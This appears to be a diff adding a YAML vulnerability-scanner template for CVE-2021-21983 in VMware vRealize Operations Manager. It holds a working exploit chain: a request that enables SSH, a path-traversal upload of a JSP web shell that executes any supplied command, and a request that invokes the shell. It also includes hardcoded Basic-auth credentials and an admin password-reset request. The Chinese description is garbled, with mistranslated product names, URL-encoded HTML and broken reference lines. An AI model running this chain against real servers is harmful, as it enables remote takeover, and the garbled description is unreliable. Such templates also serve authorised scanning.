@@ -1,0 +1,152 @@
+Id:
+VulnIde: 'vuln-Tss-5305'
+Name: 'CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞'
+CVEId: 'CVE-2021-21983'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/casa/ssh/enable'
+    Headers: |-
+      Content-Type: application/json;charset=UTF-8
+      Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE
+    PostData: |-
+      {"is_ssh_enabled":true,"is_ssh_disabled":false,"ssh_status":false}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/casa/private/config/slice/ha/certificate'
+    Headers: |-
+      Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE=
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundarysCyD1z0cA1bkcfxK
+    PostData: |-
+      ------WebKitFormBoundarysCyD1z0cA1bkcfxK
+      Content-Disposition: form-data; name="name"
+      ../../../../../usr/lib/vmware-casa/casa-webapp/webapps/casa/webs3ll.jsp
+      ------WebKitFormBoundarysCyD1z0cA1bkcfxK
+      Content-Disposition: form-data; name="file"; filename="egal"
+      Content-Type: text/html
+      <%@ page import="java.util.*,java.io.*"%>
+      <%
+      if (request.getParameter("cmd") != null) {
+      out.println("Command: " + request.getParameter("cmd") + "<BR>");
+      Process p = Runtime.getRuntime().exec(request.getParameter("cmd"));
+      OutputStream os = p.getOutputStream();
+      InputStream in = p.getInputStream();
+      DataInputStream dis = new DataInputStream(in);
+      String disr = dis.readLine();
+      while ( disr != null ) {
+      out.println(disr);
+      disr = dis.readLine();
+      }
+      }
+      %>
+      ------WebKitFormBoundarysCyD1z0cA1bkcfxK--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/casa/webs3ll.jsp?cmd=id'
+    Headers: |-
+      Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE=
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E%3C!-- raw HTML omitted --%3E[UTE-2021-21975] VMWare Operations（vROps）Manager API任意文件写入导致远程代码执行（RCE）%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3Chr%3E
+  %3Cp%3EVeritas Operations（vROps）是一款由人工智能支持的自驱动IT运营管理的工具，从应用程序到基础设施，可以优化、规划和扩展VMWare Cloud和ucci部署，同时统一公共云监控。VMware Operations Manager API“8.4和所有早期版本”容易受到服务器端请求伪造（SSRF）漏洞的攻击。成功利用此漏洞可能会导致读取或更新内部资源，在这种情况下，攻击者可以轻松窃取vROps服务器的管理凭据。通过结合[UTE-2021-21975]（https://github.com/murataydemir/CVE-2021-21975）和“UTE-2021-21983”，攻击者可以在远程Veritas Operations服务器上运行任意代码。%3C/p%3E
+  %3Cp%3E%3C!-- raw HTML omitted --%3E攻击链1，第1步：%3C!-- raw HTML omitted --%3E获取有效的授权令牌后（有关如何获取授权令牌的更多信息，请访问[UTE-2021-21975]（https://github.com/murataydemir/CVE-2021-21975），为了利用“UTE-2021-21983”漏洞，可以使用API方法的密码重置功能%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPUT /casa/os/slice/user HTTP/1.1
+  Host: vulnerablehost
+  Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE=
+  Content-Type: application/json
+  Connection: close
+  Content-Length: 47
+  {"username":"admin","password":"P@ssw0rd!"}
+  %3C/pre%3E
+  %3Cp%3E上述请求的回应如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EHTTP / 1.1
+  日期：2022年3月14日星期一10：14：04 GMT
+  服务器： Apache
+  X-VSCM - 请求标识 ： 2q0012uV
+  Set-Cookie：JSESIODID
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8857）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108857
+  https://github.com/murataydemir/CVE-2021-21983
+  https://github.com/murataydemir/CVE-2021-21975）和“UTE-2021-21983”，攻击者可以在远程Veritas
+  https://github.com/murataydemir/CVE-2021-21975），为了利用“UTE-2021-21983”漏洞，可以使用API方法的密码重置功能%3C/p%3E
+  https://user-images.githubusercontent.com/16391655/158594495-9a66f511-746e-450a-b324-f925a4b22dba.png）%3Cbr%3E
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞
+    Description: |
+      【语料描述】CVE-2021-21983-VMware vRealize Operations Manager 文件写入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E%3C!-- raw HTML omitted --%3E[UTE-2021-21975] VMWare Operations（vROps）Manager API任意文件写入导致远程代码执行（RCE）%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3Chr%3E
+      %3Cp%3EVeritas Operations（vROps）是一款由人工智能支持的自驱动IT运营管理的工具，从应用程序到基础设施，可以优化、规划和扩展VMWare Cloud和ucci部署，同时统一公共云监控。VMware Operations Manager API“8.4和所有早期版本”容易受到服务器端请求伪造（SSRF）漏洞的攻击。成功利用此漏洞可能会导致读取或更新内部资源，在这种情况下，攻击者可以轻松窃取vROps服务器的管理凭据。通过结合[UTE-2021-21975]（https://github.com/murataydemir/CVE-2021-21975）和“UTE-2021-21983”，攻击者可以在远程Veritas Operations服务器上运行任意代码。%3C/p%3E
+      %3Cp%3E%3C!-- raw HTML omitted --%3E攻击链1，第1步：%3C!-- raw HTML omitted --%3E获取有效的授权令牌后（有关如何获取授权令牌的更多信息，请访问[UTE-2021-21975]（https://github.com/murataydemir/CVE-2021-21975），为了利用“UTE-2021-21983”漏洞，可以使用API方法的密码重置功能%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPUT /casa/os/slice/user HTTP/1.1
+      Host: vulnerablehost
+      Authorization: Basic bWFpbnRlbmFuY2VBZG1pbjpTZzVzUW1ZODJLb0NZZ1dFdi9Ia0JMeGE=
+      Content-Type: application/json
+      Connection: close
+      Content-Length: 47
+      {"username":"admin","password":"P@ssw0rd!"}
+      %3C/pre%3E
+      %3Cp%3E上述请求的回应如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EHTTP / 1.1
+      日期：2022年3月14日星期一10：14：04 GMT
+      服务器： Apache
+      X-VSCM - 请求标识 ： 2q0012uV
+      Set-Cookie：JSESIODID
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8857）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8857)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8857). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
